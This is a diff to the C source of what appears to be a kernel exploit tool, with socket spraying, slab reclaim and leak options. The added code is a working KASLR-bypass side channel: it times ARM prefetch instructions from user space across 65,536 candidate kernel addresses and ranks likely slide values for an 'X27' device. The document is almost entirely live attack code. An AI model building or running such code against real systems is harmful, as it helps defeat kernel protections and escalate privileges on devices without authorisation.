@@ -1212,6 +1212,183 @@ static int run_batch(uint64_t S, const char *tag) {
     return hits;
 }
 
+/* ---- C route gate: prefetch-timing KASLR slide probe (read-only) ----
+ * X27 KASLR (disasm kaslr_early_init): slide = (seed & 0x1fffe00000),
+ * i.e. 2MB-aligned k*0x200000, k in [0, 65535]  => runtime _head is
+ * 0xffffff8008080000 + slide.  perf_event_open is EACCES here, so test
+ * whether EL0 prfm timing can tell mapped from unmapped kernel VAs.
+ * Nothing here writes kernel memory or touches any fd.
+ * -------------------------------------------------------------------- */
+static int g_kaslr_probe = 0;
+static int g_kp_reps = 16;
+static int g_kp_win = 8;
+
+#ifdef __aarch64__
+static inline uint32_t kp_prfm1(uint64_t addr) {
+    uint64_t t0, t1;
+    __asm__ volatile(
+        "isb\n\tmrs %0, cntvct_el0\n\tisb\n\t"
+        "prfm pldl1keep, [%2]\n\t"
+        "isb\n\tmrs %1, cntvct_el0\n\tisb"
+        : "=&r"(t0), "=&r"(t1) : "r"(addr) : "memory");
+    return (uint32_t)(t1 - t0);
+}
+static inline uint32_t kp_prfm8(uint64_t addr) {
+    uint64_t t0, t1;
+    __asm__ volatile(
+        "isb\n\tmrs %0, cntvct_el0\n\tisb\n\t"
+        "prfm pldl1keep, [%2]\n\tprfm pldl1keep, [%2]\n\t"
+        "prfm pldl1keep, [%2]\n\tprfm pldl1keep, [%2]\n\t"
+        "prfm pldl1keep, [%2]\n\tprfm pldl1keep, [%2]\n\t"
+        "prfm pldl1keep, [%2]\n\tprfm pldl1keep, [%2]\n\t"
+        "isb\n\tmrs %1, cntvct_el0\n\tisb"
+        : "=&r"(t0), "=&r"(t1) : "r"(addr) : "memory");
+    return (uint32_t)(t1 - t0);
+}
+#else
+static inline uint32_t kp_prfm1(uint64_t addr) { (void)addr; return 0; }
+static inline uint32_t kp_prfm8(uint64_t addr) { (void)addr; return 0; }
+#endif
+
+static uint32_t kp_score(uint64_t addr, int reps, int mode) {
+    uint32_t v[64];
+    if (reps < 4) reps = 4;
+    if (reps > 64) reps = 64;
+    for (int i = 0; i < reps; i++)
+        v[i] = mode ? kp_prfm8(addr) : kp_prfm1(addr);
+    for (int i = 1; i < reps; i++) {
+        uint32_t key = v[i];
+        int j = i - 1;
+        while (j >= 0 && v[j] > key) { v[j + 1] = v[j]; j--; }
+        v[j + 1] = key;
+    }
+    int k = reps / 4;
+    if (k < 1) k = 1;
+    uint64_t s = 0;
+    for (int i = 0; i < k; i++) s += v[i];
+    return (uint32_t)(s / (uint64_t)k);
+}
+
+struct kp_ent { uint32_t sc; uint32_t idx; };
+
+static void kp_top_add(struct kp_ent *top, int k, int *cnt, uint32_t idx, uint32_t sc, int low) {
+    if (k <= 0) return;
+    if (*cnt < k) {
+        int p = (*cnt)++;
+        top[p].idx = idx; top[p].sc = sc;
+        while (p > 0 && ((low && top[p].sc < top[p - 1].sc) || (!low && top[p].sc > top[p - 1].sc))) {
+            struct kp_ent t = top[p]; top[p] = top[p - 1]; top[p - 1] = t; p--;
+        }
+    } else {
+        int last = k - 1;
+        if ((low && sc < top[last].sc) || (!low && sc > top[last].sc)) {
+            top[last].idx = idx; top[last].sc = sc;
+            int p = last;
+            while (p > 0 && ((low && top[p].sc < top[p - 1].sc) || (!low && top[p].sc > top[p - 1].sc))) {
+                struct kp_ent t = top[p]; top[p] = top[p - 1]; top[p - 1] = t; p--;
+            }
+        }
+    }
+}
+
+static uint32_t kp_addr_score(uint64_t a, int reps) {
+    uint32_t s1 = kp_score(a, reps, 0);
+    uint32_t s2 = kp_score(a, reps, 1);
+    printf("[kp]   cal addr=%#llx prfm1=%u prfm8=%u\n", (unsigned long long)a, s1, s2);
+    return s1;
+}
+
+static int run_kaslr_probe(void) {
+    const uint64_t kbase = 0xffffff8008080000ULL;
+    const uint64_t kstep = 0x200000ULL;
+    const int KN = 65536;
+    int reps = g_kp_reps, win = g_kp_win;
+    if (reps < 4) reps = 4;
+    if (reps > 64) reps = 64;
+    if (win < 1) win = 1;
+    if (win > 64) win = 64;
+    uint64_t freq = 0;
+#ifdef __aarch64__
+    __asm__ volatile("mrs %0, cntfrq_el0" : "=r"(freq));
+#endif
+    printf("[kp] kaslr probe: base=%#llx step=%#llx n=%d reps=%d win=%d cntfrq=%llu\n",
+           (unsigned long long)kbase, (unsigned long long)kstep, KN, reps, win,
+           (unsigned long long)freq);
+    fflush(stdout);
+    uint32_t *s1 = malloc((size_t)KN * 4), *s2 = malloc((size_t)KN * 4);
+    if (!s1 || !s2) { printf("[kp] malloc failed\n"); return 1; }
+    uint64_t t0 = now_ms();
+    uint64_t sum1 = 0, sum2 = 0;
+    uint32_t mn1 = ~0u, mx1 = 0, mn2 = ~0u, mx2 = 0;
+    for (int i = 0; i < KN; i++) {
+        uint64_t a = kbase + (uint64_t)i * kstep;
+        s1[i] = kp_score(a, reps, 0);
+        s2[i] = kp_score(a, reps, 1);
+        sum1 += s1[i]; sum2 += s2[i];
+        if (s1[i] < mn1) mn1 = s1[i];
+        if (s1[i] > mx1) mx1 = s1[i];
+        if (s2[i] < mn2) mn2 = s2[i];
+        if (s2[i] > mx2) mx2 = s2[i];
+    }
+    printf("[kp] scan done in %llums: prfm1 min=%u avg=%llu max=%u | prfm8 min=%u avg=%llu max=%u\n",
+           (unsigned long long)(now_ms() - t0), mn1,
+           (unsigned long long)(sum1 / (uint64_t)KN), mx1, mn2,
+           (unsigned long long)(sum2 / (uint64_t)KN), mx2);
+    fflush(stdout);
+
+    const int TOPN = 20;
+    struct kp_ent top[20];
+    for (int mode = 0; mode < 2; mode++) {
+        uint32_t *s = mode ? s2 : s1;
+        for (int low = 1; low >= 0; low--) {
+            int cnt = 0;
+            for (int i = 0; i < KN; i++) kp_top_add(top, TOPN, &cnt, (uint32_t)i, s[i], low);
+            printf("[kp] %s top%d %s:\n", mode ? "prfm8" : "prfm1", TOPN, low ? "LOW" : "HIGH");
+            for (int j = 0; j < cnt; j++) {
+                uint32_t idx = top[j].idx;
+                printf("[kp]   #%02d k=%5u addr=%#llx score=%u\n", j + 1, idx,
+                       (unsigned long long)(kbase + (uint64_t)idx * kstep), top[j].sc);
+            }
+            fflush(stdout);
+        }
+        /* best / worst contiguous windows (sum of `win` consecutive candidates) */
+        uint64_t cur = 0;
+        for (int i = 0; i < win; i++) cur += s[i];
+        struct kp_ent wtop_low[12], wtop_high[12];
+        int cl = 0, ch = 0;
+        uint64_t best = cur, worst = cur;
+        uint32_t bidx = 0, widx = 0;
+        for (int i = 0; i + win <= KN; i++) {
+            if (i > 0) cur += (uint64_t)s[i + win - 1] - s[i - 1];
+            kp_top_add(wtop_low, 12, &cl, (uint32_t)i, (uint32_t)(cur / (uint64_t)win), 1);
+            kp_top_add(wtop_high, 12, &ch, (uint32_t)i, (uint32_t)(cur / (uint64_t)win), 0);
+            if (cur < best) { best = cur; bidx = (uint32_t)i; }
+            if (cur > worst) { worst = cur; widx = (uint32_t)i; }
+        }
+        printf("[kp] %s window(%d) LOW-AVG candidates:\n", mode ? "prfm8" : "prfm1", win);
+        for (int j = 0; j < cl; j++)
+            printf("[kp]   #%02d k=%5u addr=%#llx avg=%u\n", j + 1, wtop_low[j].idx,
+                   (unsigned long long)(kbase + (uint64_t)wtop_low[j].idx * kstep), wtop_low[j].sc);
+        printf("[kp] %s window(%d) HIGH-AVG candidates:\n", mode ? "prfm8" : "prfm1", win);
+        for (int j = 0; j < ch; j++)
+            printf("[kp]   #%02d k=%5u addr=%#llx avg=%u\n", j + 1, wtop_high[j].idx,
+                   (unsigned long long)(kbase + (uint64_t)wtop_high[j].idx * kstep), wtop_high[j].sc);
+        fflush(stdout);
+        (void)best; (void)worst; (void)bidx; (void)widx;
+    }
+
+    uint64_t local = 0;
+    printf("[kp] calibration (same reps=%d):\n", reps);
+    kp_addr_score((uint64_t)(uintptr_t)&local, reps);
+    kp_addr_score(0x10000ULL, reps);
+    kp_addr_score(kbase, reps);
+    kp_addr_score(0xffffff8000000000ULL, reps);
+    kp_addr_score(0xffffffc000000000ULL, reps);
+    fflush(stdout);
+    free(s1); free(s2);
+    return 0;
+}
+
 int main(int argc, char **argv) {
     for (int i = 1; i < argc; i++) {
         if (!strcmp(argv[i], "--pre-slabs") && i + 1 < argc) g_pre_slabs = atoi(argv[++i]);
@@ -1251,6 +1428,9 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--verify")) g_verify_s = 1;
         else if (!strcmp(argv[i], "--keep-partial")) g_keep_partial = 1;
         else if (!strcmp(argv[i], "--hold")) g_hold = 1;
+        else if (!strcmp(argv[i], "--kaslr-probe")) g_kaslr_probe = 1;
+        else if (!strcmp(argv[i], "--kp-reps") && i + 1 < argc) g_kp_reps = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--kp-win") && i + 1 < argc) g_kp_win = atoi(argv[++i]);
         else {
             printf("usage: %s [--pre-slabs N] [--post-slabs N] [--burst-socks N]"
                    " [--spray-socks N] [--probe] [--no-spray] [--threads N]"
@@ -1271,6 +1451,7 @@ int main(int argc, char **argv) {
         setrlimit(RLIMIT_NOFILE, &rl);
     }
     pin_cpu(g_parent_cpu);
+    if (g_kaslr_probe) return run_kaslr_probe();
     uint64_t t0 = now_ms();
     g_t0 = t0;
     printf("[rc] x27 reclaim: pre=%d slabs post=%d slabs burst=%d spray=%d probe=%d parent_cpu=%d leak_cpu=%d\n",
